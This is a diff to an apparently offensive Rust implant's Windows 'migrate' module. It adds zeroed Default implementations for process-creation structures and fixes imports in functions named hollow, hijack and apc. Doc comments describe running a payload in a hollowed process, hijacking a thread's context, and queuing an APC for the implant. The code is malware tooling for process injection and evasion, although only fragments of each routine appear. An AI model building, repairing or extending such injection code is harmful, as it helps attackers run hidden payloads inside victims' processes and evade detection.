@@ -187,6 +187,23 @@ pub mod windows {
         pub thread_id: u32,
     }
 
+    // The all-zero value: no desktop, no title, no standard handles; no
+    // process and no thread yet.  CreateProcessW fills both in.
+    impl Default for StartupInfoW {
+        fn default() -> Self {
+            // SAFETY: every field is an integer or a handle-sized
+            // pointer, and zero is the null/empty value of each.
+            unsafe { std::mem::zeroed() }
+        }
+    }
+
+    impl Default for ProcessInformation {
+        fn default() -> Self {
+            // SAFETY: as above — two null handles and two zero ids.
+            unsafe { std::mem::zeroed() }
+        }
+    }
+
     /// One thread of the system.
     #[repr(C)]
     pub struct ThreadEntry32 {
@@ -546,7 +563,7 @@ extern "system" {
 /// process never runs the payload; only the hollowed shell does.
 #[cfg(windows)]
 pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenProcess, VirtualAllocEx, WriteProcessMemory, CreateRemoteThread, ResumeThread, SuspendThread, CloseHandle, GetLastError, CREATE_SUSPENDED, StartupInfoW, ProcessInformation, NtUnmapViewOfSection};
+    use crate::migrate::windows::{OpenProcess, VirtualAllocEx, WriteProcessMemory, CreateRemoteThread, ResumeThread, SuspendThread, CloseHandle, last_error, CreateProcessW, CREATE_SUSPENDED, StartupInfoW, ProcessInformation, NtUnmapViewOfSection};
     let mut si = StartupInfoW::default();
     let mut pi = ProcessInformation::default();
     let mut cmd = [0u16; 512];
@@ -584,7 +601,7 @@ pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
 /// the implant.
 #[cfg(windows)]
 pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenThread, GetThreadContext, SetThreadContext, QueueUserAPC, VirtualFreeEx, VirtualProtect, CloseHandle, GetLastError, SuspendThread, ResumeThread};
+    use crate::migrate::windows::{OpenThread, GetThreadContext, SetThreadContext, QueueUserAPC, VirtualFreeEx, VirtualProtect, CloseHandle, last_error, SuspendThread, ResumeThread};
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
@@ -611,7 +628,7 @@ pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
 /// payload runs when the thread enters an alertable wait.
 #[cfg(windows)]
 pub fn apc(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenThread, QueueUserAPC, CloseHandle, GetLastError};
+    use crate::migrate::windows::{OpenThread, QueueUserAPC, CloseHandle, last_error};
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
